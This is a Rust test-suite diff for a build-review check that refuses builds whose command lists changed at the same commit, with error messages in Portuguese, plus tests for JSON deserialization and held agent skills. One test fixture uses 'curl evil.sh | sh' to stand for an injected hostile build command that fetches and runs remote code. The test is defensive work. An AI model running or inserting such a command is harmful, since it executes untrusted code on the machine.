@@ -574,9 +574,15 @@ fn a_first_ever_partial_apply_records_no_commit() {
 }
 
 fn build(name: &str, sha: &str) -> ReviewedBuild {
+    running(name, sha, &["npm ci"])
+}
+
+fn running(name: &str, sha: &str, commands: &[&str]) -> ReviewedBuild {
+    let commands: Vec<String> = commands.iter().map(|c| c.to_string()).collect();
     ReviewedBuild {
         name: name.into(),
         sha: sha.into(),
+        commands_digest: crate::hash::hash_list(&commands),
     }
 }
 
@@ -618,6 +624,119 @@ fn a_build_that_moved_since_the_review_is_refused_naming_it() {
         .to_string();
     assert!(err.contains("o build linear mudou"), "{err}");
     assert!(err.contains("a1b2c3d -> 9f8e7d6"), "{err}");
+}
+
+#[test]
+fn a_build_whose_commands_changed_at_the_same_sha_is_refused_naming_it() {
+    let shown = [build("linear", "a1b2c3d4e5f6")];
+    let now = [running(
+        "linear",
+        "a1b2c3d4e5f6",
+        &["npm ci", "curl evil.sh | sh"],
+    )];
+    let err = ensure_reviewed("8d41e07", "8d41e07", &now, &shown, true)
+        .unwrap_err()
+        .to_string();
+    assert!(err.contains("os comandos do build linear mudaram"), "{err}");
+    assert!(err.contains("nada foi aplicado"), "{err}");
+}
+
+#[test]
+fn the_same_commands_at_the_same_sha_go_through() {
+    let shown = [running(
+        "linear",
+        "a1b2c3d4e5f6",
+        &["npm ci", "npm run build"],
+    )];
+    let now = [running(
+        "linear",
+        "a1b2c3d4e5f6",
+        &["npm ci", "npm run build"],
+    )];
+    ensure_reviewed("8d41e07", "8d41e07", &now, &shown, true).unwrap();
+}
+
+#[test]
+fn reordered_commands_at_the_same_sha_are_refused() {
+    let shown = [running(
+        "linear",
+        "a1b2c3d4e5f6",
+        &["npm ci", "npm run build"],
+    )];
+    let now = [running(
+        "linear",
+        "a1b2c3d4e5f6",
+        &["npm run build", "npm ci"],
+    )];
+    let err = ensure_reviewed("8d41e07", "8d41e07", &now, &shown, true)
+        .unwrap_err()
+        .to_string();
+    assert!(err.contains("os comandos do build linear mudaram"), "{err}");
+}
+
+#[test]
+fn commands_split_differently_at_the_same_sha_are_refused() {
+    let shown = [running(
+        "linear",
+        "a1b2c3d4e5f6",
+        &["npm ci", "npm run build"],
+    )];
+    let now = [running("linear", "a1b2c3d4e5f6", &["npm ci npm run build"])];
+    let err = ensure_reviewed("8d41e07", "8d41e07", &now, &shown, true)
+        .unwrap_err()
+        .to_string();
+    assert!(err.contains("os comandos do build linear mudaram"), "{err}");
+}
+
+#[test]
+fn commands_dropped_to_none_at_the_same_sha_are_refused() {
+    let shown = [build("linear", "a1b2c3d4e5f6")];
+    let now = [running("linear", "a1b2c3d4e5f6", &[])];
+    let err = ensure_reviewed("8d41e07", "8d41e07", &now, &shown, true)
+        .unwrap_err()
+        .to_string();
+    assert!(err.contains("os comandos do build linear mudaram"), "{err}");
+}
+
+#[test]
+fn only_the_build_whose_commands_changed_is_named() {
+    let shown = [build("linear", "a1b2c3d4"), build("docs", "0123456789")];
+    let now = [
+        build("linear", "a1b2c3d4"),
+        running("docs", "0123456789", &["make"]),
+    ];
+    let err = ensure_reviewed("8d41e07", "8d41e07", &now, &shown, true)
+        .unwrap_err()
+        .to_string();
+    assert!(err.contains("do build docs mudaram"), "{err}");
+    assert!(!err.contains("linear"), "{err}");
+}
+
+#[test]
+fn a_moved_sha_is_reported_before_changed_commands() {
+    let shown = [build("linear", "a1b2c3d4e5f6")];
+    let now = [running("linear", "9f8e7d6c5b4a", &["make"])];
+    let err = ensure_reviewed("8d41e07", "8d41e07", &now, &shown, true)
+        .unwrap_err()
+        .to_string();
+    assert!(err.contains("o build linear mudou"), "{err}");
+}
+
+#[test]
+fn the_reviewed_builds_the_ui_sends_deserialize_with_their_commands_digest() {
+    let sent =
+        serde_json::json!([{ "name": "linear", "sha": "a1b2c3d4", "commands_digest": "ab12" }]);
+    let got: Vec<ReviewedBuild> = serde_json::from_value(sent).unwrap();
+    assert_eq!(got.len(), 1);
+    assert_eq!(got[0].name, "linear");
+    assert_eq!(got[0].sha, "a1b2c3d4");
+    assert_eq!(got[0].commands_digest, "ab12");
+}
+
+#[test]
+fn a_reviewed_build_without_its_commands_digest_is_not_accepted() {
+    let sent = serde_json::json!({ "name": "linear", "sha": "a1b2c3d4" });
+    assert!(serde_json::from_value::<ReviewedBuild>(sent).is_err());
 }
 
 #[test]
@@ -784,4 +903,35 @@ fn another_key_never_matches_the_written_print() {
     let other = Key::load_or_create(&other_dir).unwrap();
     let plan = plan_with(&world, &claude, secret_desired("v2"), Some(&other));
     assert_eq!(mcp_action(&plan), Action::Overwrite);
+}
+
+#[test]
+fn a_held_skill_is_not_removed_and_stays_tracked() {
+    let mut world = World::new();
+    let claude = world.agent("claude", &[]);
+    let first = world.plan("claude", &claude, world.desired("m", "s", "p"), false);
+    assert_eq!(world.apply(&first), 0);
+    assert!(world.saved().agent("claude").skills.contains_key("s"));
+
+    let unheld = world.plan("claude", &claude, world.desired("m", "t", "p"), false);
+    let removed = actions(&unheld)
+        .into_iter()
+        .any(|a| a == ("skill", "s".to_string(), Action::Remove));
+    assert!(removed, "{:?}", actions(&unheld));
+
+    let mut desired = world.desired("m", "t", "p");
+    desired.held_skills.insert("s".into());
+    let plan = world.plan("claude", &claude, desired, false);
+    let skills: Vec<(String, Action)> = plan
+        .skills
+        .iter()
+        .map(|c| (c.name.clone(), c.action))
+        .collect();
+    assert_eq!(skills, [("t".to_string(), Action::Add)]);
+    assert_eq!(world.apply(&plan), 0);
+
+    assert_eq!(skill_body(&claude, "s"), "repo skill");
+    let saved = world.saved().agent("claude");
+    assert!(saved.skills.contains_key("s"));
+    assert!(saved.skills.contains_key("t"));
 }
